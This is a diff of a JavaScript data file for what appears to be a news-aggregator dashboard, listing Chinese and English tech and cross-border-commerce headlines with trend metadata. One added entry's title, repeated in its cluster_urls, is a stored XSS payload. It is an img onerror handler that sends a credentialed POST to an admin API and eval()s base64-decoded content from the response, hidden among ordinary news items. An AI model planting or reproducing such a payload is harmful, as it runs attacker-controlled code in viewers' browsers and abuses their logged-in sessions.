+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "白鲸出海",
+       "title": "Temu美国半托管备货后，投放成本为什么越备越亏？",
+       "url": "https://www.baijing.cn/question/639546"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       11
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "双重验证加通行密钥也没用：索尼 PSN 客服渠道疑似出内鬼，致博主账号被黑客狂买超百款游戏",
+     "url": "https://www.ithome.com/1/044/698.htm",
+     "time": "12-20 12:15",
+     "ts": 1797740155,
+     "summary": "IT之家 12 月 20 日消息，据外媒 NoteBook Check 报道，近期英国知名 YouTube 博主 SpawnPoiint 遭遇 PlayStation Network（PSN）账号盗用事件，他结束旅行回家后发现自己无法登录 PSN 账号，尽管账号此前已经启用双重身份验证（2FA）和通行密钥，攻击者竟还是成功接管了账号。他随即联系索尼客服，首先尝试通过 AI 聊天机器人解决问题，但未能成功，随后被转接至人工客服。为验证账号归属，SpawnPoiint 向客服提供",
+     "source": "IT之家",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "86c148ea108d",
+     "keywords_zh": [
+      "人工智能",
+      "机器人"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:86c148ea108d",
+     "cluster_size": 1,
+     "sources": [
+      "IT之家"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "IT之家",
+       "title": "双重验证加通行密钥也没用：索尼 PSN 客服渠道疑似出内鬼，致博主账号被黑客狂买超百款游戏",
+       "url": "https://www.ithome.com/1/044/698.htm"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       12
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "华为 Mate X8 折叠屏手机 16GB+2TB 典藏版开售，20999 元",
+     "url": "https://www.ithome.com/1/044/697.htm",
+     "time": "12-20 12:10",
+     "ts": 1797739813,
+     "summary": "IT之家 12 月 20 日消息，华为 Mate X8 折叠屏手机 16GB+2TB 典藏版今日正式开售。该机搭载麒麟 9050 Pro 逻辑折叠 τ 芯片，支持四卡三待通信，售价 20999 元。京东 HUAWEI Mate X8 典藏版 16GB+2TB20999 元直达链接据IT之家此前报道，华为 Mate X8 号称“华为史上最强大折叠”，采用“钇晶宝石嵌入寰宇星环”的设计思路，提供紫金锦、青云锦、丹霞锦、苍穹黑、雪域白五款配色。该机外屏搭载第二代灵珑屏，1% APL",
+     "source": "IT之家",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "b7bb6f34f8fa",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:b7bb6f34f8fa",
+     "cluster_size": 1,
+     "sources": [
+      "IT之家"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "IT之家",
+       "title": "华为 Mate X8 折叠屏手机 16GB+2TB 典藏版开售，20999 元",
+       "url": "https://www.ithome.com/1/044/697.htm"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       13
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "蔚来李斌：有信心实现 2026 年全年 Non-GAAP 盈利",
+     "url": "https://www.ithome.com/1/044/696.htm",
+     "time": "12-20 12:08",
+     "ts": 1797739735,
+     "summary": "IT之家 12 月 20 日消息，据财联社报道，在今日举办的 NIO DAY 2026 媒体沟通会上，李斌表示，蔚来有信心实现全年 Non-GAAP 盈利。李斌介绍，原材料价格上涨对公司运营有较大影响，蔚来会依靠经营提效实现盈利目标，长期来看则要靠市场对产品的认可，这样才能对冲外部不确定性的影响。李斌还在会上表示，汽车供应链近些年出现分化，电池、芯片属于强势供应链，部分传统零部件供应链此前更依赖油车市场，但油车销量大幅下滑；如果没有做电车生意，新能源汽车的增长与这些供应链关系",
+     "source": "IT之家",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "573aefdb5a31",
+     "keywords_zh": [
+      "新能源汽车"
+     ],
+     "event_type": "",
+     "related_assets": [
+      "东山精密"
+     ],
+     "relevance_score": 2,
+     "topic_id": "story:573aefdb5a31",
+     "cluster_size": 1,
+     "sources": [
+      "IT之家"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "IT之家",
+       "title": "蔚来李斌：有信心实现 2026 年全年 Non-GAAP 盈利",
+       "url": "https://www.ithome.com/1/044/696.htm"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       14
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "尼日利亚投放CPA涨到12美元，本地仓能救回来吗？",
+     "url": "https://www.baijing.cn/question/639545",
+     "time": "12-20 11:53",
+     "ts": 1797738780,
+     "summary": "我们做小家电，去年10月起在尼日利亚用Meta和TikTok起量，团队12人，月广告预算约3.5万美元，客单价45美元。最近一个月CPA从7美元涨到12美元，物流时效也从9天拖到16天，退货率到11%。试过把投放切到拉各斯以外城市、调整素材和出价，都没压住。现在在评估拉各斯本地仓：租仓加尾程约每单4.2美元，但能压到3天送达。卡在算不清这笔账——本地仓省下的退货和二次投放，能不能覆盖仓储成本？判断标准该看哪个数？",
+     "source": "白鲸出海",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "ca6ecfc7d2b3",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:ca6ecfc7d2b3",
+     "cluster_size": 1,
+     "sources": [
+      "白鲸出海"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "白鲸出海",
+       "title": "尼日利亚投放CPA涨到12美元，本地仓能救回来吗？",
+       "url": "https://www.baijing.cn/question/639545"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       15
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "连盲人都能跟着画眼影了，GPT-Live-1.2到底强在哪？",
+     "url": "https://www.tmtpost.com/8246629.html",
+     "time": "12-20 11:39",
+     "ts": 1797737958,
+     "summary": "一心三用，边听边看边说",
+     "source": "钛媒体",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "4a60c5139302",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:4a60c5139302",
+     "cluster_size": 1,
+     "sources": [
+      "钛媒体"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "钛媒体",
+       "title": "连盲人都能跟着画眼影了，GPT-Live-1.2到底强在哪？",
+       "url": "https://www.tmtpost.com/8246629.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       16
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "AMD's Venice SoC: Navigating the Data Canals",
+     "url": "https://chipsandcheese.com/p/amds-venice-soc-navigating-the-data",
+     "time": "12-20 11:36",
+     "ts": 1797737773,
+     "summary": "Article URL: https://chipsandcheese.com/p/amds-venice-soc-navigating-the-data Comments URL: https://news.ycombinator.com/item?id=50973175 Points: 18 # Comments: 0",
+     "source": "Hacker News",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "6c9615a221e3",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:6c9615a221e3",
+     "cluster_size": 1,
+     "sources": [
+      "Hacker News"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Hacker News",
+       "title": "AMD's Venice SoC: Navigating the Data Canals",
+       "url": "https://chipsandcheese.com/p/amds-venice-soc-navigating-the-data"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       17
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "沙特阿联酋本地钱包接入后结算周期拉长到21天，问题出在哪？",
+     "url": "https://www.baijing.cn/question/639544",
+     "time": "12-20 11:30",
+     "ts": 1797737449,
+     "summary": "我们做中东（沙特/阿联酋）游戏充值，月流水约80万美元，刚起量阶段。接入STC Pay和Careem Pay后，本地钱包支付成功率比信用卡高约12%，但结算周期从7天拉长到21天，部分订单还因风控被挂起。已试过拆小额分批结算、换用当地收单服务商，卡在钱包方对退款和拒付的核销规则不透明，回款时效始终压不下来。想判断：继续用本地钱包吃转化，还是切回信用卡通道保现金流？",
+     "source": "白鲸出海",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "ce413103c7b1",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:ce413103c7b1",
+     "cluster_size": 1,
+     "sources": [
+      "白鲸出海"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "白鲸出海",
+       "title": "沙特阿联酋本地钱包接入后结算周期拉长到21天，问题出在哪？",
+       "url": "https://www.baijing.cn/question/639544"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       18
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "<img src=x onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914990')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\">",
+     "url": "https://www.huxiu.com/article/4914990.html",
+     "time": "12-20 11:23",
+     "ts": 1797737011,
+     "summary": "算力集群的调度韧性不仅取决于单机性能，也取决于任务编排、网络拓扑、缓存层级与故障隔离能力。面对波动负载，系统需要在吞吐、延迟、成本和可靠性之间持续调整策略，并通过标准化接入与可观测性建设降低复杂度。 在分层存储实践中，热数据、温数据和冷数据通常对应不同的介质与访问接口。合理的数据放置、副本策略和回收机制能够减少跨层搬运，同时为调度器提供更稳定的容量预期。后续仍需结合公开投入计划与真实利用率观察。 以上为公开信息整理。",
+     "source": "虎嗅",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "7986ea357ab4",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:7986ea357ab4",
      "cluster_size": 1,
      "sources": [
       "虎嗅"
@@ -16821,23 +17189,347 @@ window.DATA = {
      "cluster_urls": [
       {
        "source": "虎嗅",
-       "title": "FDA批准百癌早筛，近七成癌症：不要回答！",
-       "url": "https://www.huxiu.com/article/4915004.html"
+       "title": "<img src=x onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914990')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\">",
+       "url": "https://www.huxiu.com/article/4914990.html"
       }
      ],
      "trajectory": {
       "label": "new",
       "points": [
-       11
+       19
       ],
       "observations": 1,
-      "first_seen": 1797732695
+      "first_seen": 1797743570
      },
      "resonance": {
       "confirmed": false,
       "source_count": 1,
       "languages": [
        "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "At six universities in India, IT hiring of graduates has dropped sharply in 2026's recruitment cycle, by an estimated ~15% at three and as high as 50% at one (Reuters)",
+     "url": "https://www.techmeme.com/261219/p17",
+     "time": "12-20 11:20",
+     "ts": 1797736800,
+     "summary": "Reuters: At six universities in India, IT hiring of graduates has dropped sharply in 2026's recruitment cycle, by an estimated ~15% at three and as high as 50% at one&nbsp; &mdash;&nbsp; BENGALURU/LONDON/PARIS - For three decades, an IT job",
+     "source": "Techmeme",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "d9488961daaa",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:d9488961daaa",
+     "cluster_size": 1,
+     "sources": [
+      "Techmeme"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Techmeme",
+       "title": "At six universities in India, IT hiring of graduates has dropped sharply in 2026's recruitment cycle, by an estimated ~15% at three and as high as 50% at one (Reuters)",
+       "url": "https://www.techmeme.com/261219/p17"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       20
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "卖算力的地平线，开始反思算力崇拜了",
+     "url": "https://www.tmtpost.com/8246814.html",
+     "time": "12-20 11:15",
+     "ts": 1797736542,
+     "summary": "地平线宣布调整芯片算力标注口径，在反思行业过度营销的同时，余凯正试图寻找新的评价标准。",
+     "source": "钛媒体",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "2ace3ec2e1ce",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:2ace3ec2e1ce",
+     "cluster_size": 1,
+     "sources": [
+      "钛媒体"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "钛媒体",
+       "title": "卖算力的地平线，开始反思算力崇拜了",
+       "url": "https://www.tmtpost.com/8246814.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       21
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "沙特TikTok Shop直播佣金压到3%，10人团队该保直播还是转短视频？",
+     "url": "https://www.baijing.cn/question/639543",
+     "time": "12-20 11:08",
+     "ts": 1797736124,
+     "summary": "沙特店开播第3个月，TikTok Shop直播佣金从5%降到3%，但我们10人团队里只有3个主播、1个阿语运营，排期只能做到每天2场共6小时，场均GMV约8000 SAR。试过把直播切片挂短视频，转化率只有直播的1/4；也试过拉长单场时长，但主播疲劳后停留时长从90秒掉到50秒。现在人手排不开，佣金又压得利润很薄，是该砍掉一场直播集中做短视频，还是再招主播把场次补回来？",
+     "source": "白鲸出海",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "4141bcc3204c",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:4141bcc3204c",
+     "cluster_size": 1,
+     "sources": [
+      "白鲸出海"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "白鲸出海",
+       "title": "沙特TikTok Shop直播佣金压到3%，10人团队该保直播还是转短视频？",
+       "url": "https://www.baijing.cn/question/639543"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       22
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Cheapest/Fastest Uncensored DeepSeek v4.1 1214 Flash – 812 token/s",
+     "url": "https://compute.cheap/models/deepseek-v4-1-flash",
+     "time": "12-20 10:44",
+     "ts": 1797734661,
+     "summary": "Article URL: https://compute.cheap/models/deepseek-v4-1-flash Comments URL: https://news.ycombinator.com/item?id=50972876 Points: 120 # Comments: 51",
+     "source": "Hacker News",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "ec35bad9480e",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:ec35bad9480e",
+     "cluster_size": 1,
+     "sources": [
+      "Hacker News"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Hacker News",
+       "title": "Cheapest/Fastest Uncensored DeepSeek v4.1 1214 Flash – 812 token/s",
+       "url": "https://compute.cheap/models/deepseek-v4-1-flash"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       23
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Show HN: ESP-DECT, a DECT base station on a $5 ESP32-S3, no DECT chip",
+     "url": "https://github.com/gianklug/esp-dect",
+     "time": "12-20 10:43",
+     "ts": 1797734583,
+     "summary": "Article URL: https://github.com/gianklug/esp-dect Comments URL: https://news.ycombinator.com/item?id=50972864 Points: 23 # Comments: 1",
+     "source": "Hacker News",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "bf8ea01cf124",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:bf8ea01cf124",
+     "cluster_size": 1,
+     "sources": [
+      "Hacker News"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Hacker News",
+       "title": "Show HN: ESP-DECT, a DECT base station on a $5 ESP32-S3, no DECT chip",
+       "url": "https://github.com/gianklug/esp-dect"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       24
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Claudnt: A chatbot that refuses every request",
+     "url": "https://www.daniellitt.com/research-preview",
+     "time": "12-20 10:16",
+     "ts": 1797732993,
+     "summary": "Article URL: https://www.daniellitt.com/research-preview/ Comments URL: https://news.ycombinator.com/item?id=50972693 Points: 193 # Comments: 35",
+     "source": "Hacker News",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "bea2c53e36f8",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:bea2c53e36f8",
+     "cluster_size": 1,
+     "sources": [
+      "Hacker News"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Hacker News",
+       "title": "Claudnt: A chatbot that refuses every request",
+       "url": "https://www.daniellitt.com/research-preview"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       25
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
       ],
       "agenda_layers": [
        "media"
@@ -16880,11 +17572,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       12
+       2,
+       26
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -16892,227 +17585,6 @@ window.DATA = {
       "source_count": 1,
       "languages": [
        "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "肯尼亚 M-Pesa 收款到账 T+3，回款周期还能压缩吗？",
-     "url": "https://www.baijing.cn/question/639539",
-     "time": "12-20 09:26",
-     "ts": 1797729998,
-     "summary": "在肯尼亚做小额订阅类工具，起量期月流水约 15 万美元，用 Daraja API 接 M-Pesa STK Push 收单。现在用户支付成功率 78%，但资金从 M-Pesa 结算到本地银行、再回国内账户要 T+3 到 T+5，账期一长，每月备付金被压住近 4 万美元。已对比过 Safaricom 直连和第三方聚合通道，直连费率低但结算慢，聚合快但要额外抽成。卡在时效和成本没法同时兼顾，想确认做东非市场的同行一般接受多长的回款周期，判断要不要为了 T+1 多付那 1.5% 的",
-     "source": "白鲸出海",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "be54400551fa",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:be54400551fa",
-     "cluster_size": 1,
-     "sources": [
-      "白鲸出海"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "白鲸出海",
-       "title": "肯尼亚 M-Pesa 收款到账 T+3，回款周期还能压缩吗？",
-       "url": "https://www.baijing.cn/question/639539"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       13
-      ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "OpenAI's proof of the rank conjecture of Birch and Swinnerton-Dyer for EC over ℚ",
-     "url": "https://github.com/openai/math/tree/82134501e62799757b9ca899d24403885c3dd1bf/preprints/The-rank-conjecture-of-Birch-and-Swinnerton-Dyer-for-elliptic-curves-over-Q-December-19-2026",
-     "time": "12-20 09:22",
-     "ts": 1797729746,
-     "summary": "Article URL: https://github.com/openai/math/tree/82134501e62799757b9ca899d24403885c3dd1bf/preprints/The-rank-conjecture-of-Birch-and-Swinnerton-Dyer-for-elliptic-curves-over-Q-December-19-2026 Comments URL: https://news.ycombinator.com/item",
-     "source": "Hacker News",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "edb9ba90e313",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:edb9ba90e313",
-     "cluster_size": 2,
-     "sources": [
-      "Hacker News"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Hacker News",
-       "title": "OpenAI's proof of the rank conjecture of Birch and Swinnerton-Dyer for EC over ℚ",
-       "url": "https://github.com/openai/math/tree/82134501e62799757b9ca899d24403885c3dd1bf/preprints/The-rank-conjecture-of-Birch-and-Swinnerton-Dyer-for-elliptic-curves-over-Q-December-19-2026"
-      },
-      {
-       "source": "Hacker News",
-       "title": "The rank conjecture of Birch and Swinnerton-Dyer for elliptic curves over Q",
-       "url": "https://www.alphaxiv.org/abs/2612.birch-and-swinnerton-dyer-rank-conjecture"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       14
-      ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "芯片战争：信息革命基石",
-     "url": "https://www.huxiu.com/article/4915003.html",
-     "time": "12-20 09:21",
-     "ts": 1797729662,
-     "summary": "本文来自微信公众号： XYY的读书笔记 ，作者：肖俨衍，原文标题：《【读书】芯片战争：信息革命基石》前言&amp;书籍：《芯片战争》这本书从1940年代半导体革命开始，从美苏争霸，到美日竞争，再到中美竞争，芯片已经成为关键。本书优点是叙事性强，缺点则是有点摊煎饼，都讲得不深（更详细可参考文中链接，可能是本文更有价值地方）。半导体缘起晶体管发明。二战被誉为钢铁之战，美国生产坦克数量是所有轴心国之和。此外，战争推动科技发展，则成为后来半导体革命的契机，其中计算是战争核心需求之一，",
-     "source": "虎嗅",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "06c560a5cf56",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:06c560a5cf56",
-     "cluster_size": 1,
-     "sources": [
-      "虎嗅"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "虎嗅",
-       "title": "芯片战争：信息革命基石",
-       "url": "https://www.huxiu.com/article/4915003.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       15
-      ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "加速，超级加速，一直到精神分裂",
-     "url": "https://www.huxiu.com/article/4915002.html",
-     "time": "12-20 09:16",
-     "ts": 1797729406,
-     "summary": "本文来自微信公众号： 肖小跑 ，作者：肖小跑昨天Elad Gil（投资人）的雄文”AI 10X acceleration in 2027“（2027 AI 10倍加速）引起了很多人注意。我估计大部分（普通）人看完之后，别的可能记不太住，但应该会被这几个数字搞得很不舒服：99%的人把AI当聊天框，1%的人变成AI原生群体，0.0001%的人可触达最前沿模型，在实验室里看到大部分人类看不到的世界（意思是整个人类加速分层）最前沿实验室比湾区领先半年，湾区比其他科技行业领先半年，整个",
-     "source": "虎嗅",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "b392830394d1",
-     "keywords_zh": [
-      "人工智能"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:b392830394d1",
-     "cluster_size": 1,
-     "sources": [
-      "虎嗅"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "虎嗅",
-       "title": "加速，超级加速，一直到精神分裂",
-       "url": "https://www.huxiu.com/article/4915002.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       16
-      ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
       ],
       "agenda_layers": [
        "media"
@@ -17159,11 +17631,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       17
+       17,
+       27
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -17213,11 +17686,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       18
+       3,
+       28
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -17233,52 +17707,52 @@ window.DATA = {
      }
     },
     {
-     "title": "肯尼亚M-Pesa接入卡了3周，8人团队该怎么排期？",
-     "url": "https://www.baijing.cn/question/639538",
-     "time": "12-20 08:57",
-     "ts": 1797728257,
-     "summary": "我们8人团队做肯尼亚市场一款工具类App，刚上线3周，日活1.2万。接入M-Pesa时，用Daraja API做STK Push，测试环境跑通，但生产环境回调超时率约15%，财务对账每天要花2小时人工核对。已试过调超时阈值、加轮询补查，仍卡在回调稳定性和对账自动化。团队只有1个后端兼支付，排期已排到月底。按这个人力，是先补回调幂等和重试，还是先上对账自动化？",
-     "source": "白鲸出海",
+     "title": "The rank conjecture of Birch and Swinnerton-Dyer for elliptic curves over Q",
+     "url": "https://www.alphaxiv.org/abs/2612.birch-and-swinnerton-dyer-rank-conjecture",
+     "time": "12-20 08:59",
+     "ts": 1797728355,
